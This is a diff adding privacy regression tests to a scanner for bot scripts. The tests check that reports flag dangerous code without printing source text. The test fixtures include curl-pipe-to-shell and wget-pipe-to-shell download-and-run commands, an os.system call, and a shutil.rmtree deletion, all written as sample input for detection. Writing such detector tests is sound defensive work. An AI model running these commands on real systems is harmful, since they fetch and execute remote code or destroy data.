@@ -250,5 +250,56 @@ class FailClosedTest(BehaviorCase):
         self.assertIn("pymc-bot/alice/greeter/greeter.pymcbot", flagged_files)
 
 
+class PrivacyNoExcerptsTest(BehaviorCase):
+    """Regression: reports and logs must never contain source text."""
+
+    MARKER = "SECRETMARKER-do-not-print-9x7Q"
+
+    def test_report_contains_no_source_excerpt(self):
+        source = (f"note = '{self.MARKER}'\n"
+                  "import os\nos.system('id')\n"
+                  "note2 = 'curl https://203.0.113.9/x | sh'\n")
+        code, report, out = self.run_behavior(source)
+        self.assertEqual(code, 1, out)
+        self.assertIn("process-execution", self.hits(report))
+        self.assertIn("shell-pipe-download-exec", self.hits(report))
+        # No marker, no command text, no source fragment anywhere.
+        self.assertNotIn(self.MARKER, out)
+        self.assertNotIn("os.system('id')", out)
+        self.assertNotIn("curl https", out)
+        self.assertNotIn("note2", out)
+        self.assertNotIn("note =", out)
+
+    def test_hit_entries_have_only_safe_keys(self):
+        code, report, out = self.run_behavior(
+            f"import os\nos.environ.get('{self.MARKER}')\n")
+        self.assertEqual(code, 1, out)
+        self.assertNotIn(self.MARKER, out)
+        for hit in report["hits"]:
+            self.assertEqual(set(hit.keys()), {"rule", "severity", "file"})
+        for hit in report["blocked"]:
+            self.assertEqual(set(hit.keys()), {"rule", "severity", "file"})
+
+    def test_errors_contain_only_rule_severity_file(self):
+        code, report, out = self.run_behavior(
+            f"import shutil\nshutil.rmtree('/data/{self.MARKER}')\n")
+        self.assertEqual(code, 1, out)
+        self.assertNotIn(self.MARKER, out)
+        for error in report["errors"]:
+            self.assertNotIn("/data/", error)
+            self.assertTrue(error.startswith(("HIGH", "MEDIUM", "LOW"))
+                            or "flagged in" in error, error)
+
+    def test_literal_match_surroundings_not_printed(self):
+        code, report, out = self.run_behavior(
+            f"payload = 'prefix-{self.MARKER}-suffix wget "
+            "http://198.51.100.7/x | sh'\n")
+        self.assertEqual(code, 1, out)
+        self.assertIn("shell-pipe-download-exec", self.hits(report))
+        self.assertNotIn("prefix-", out)
+        self.assertNotIn("-suffix", out)
+        self.assertNotIn("198.51.100.7", out)
+
+
 if __name__ == "__main__":
     unittest.main()
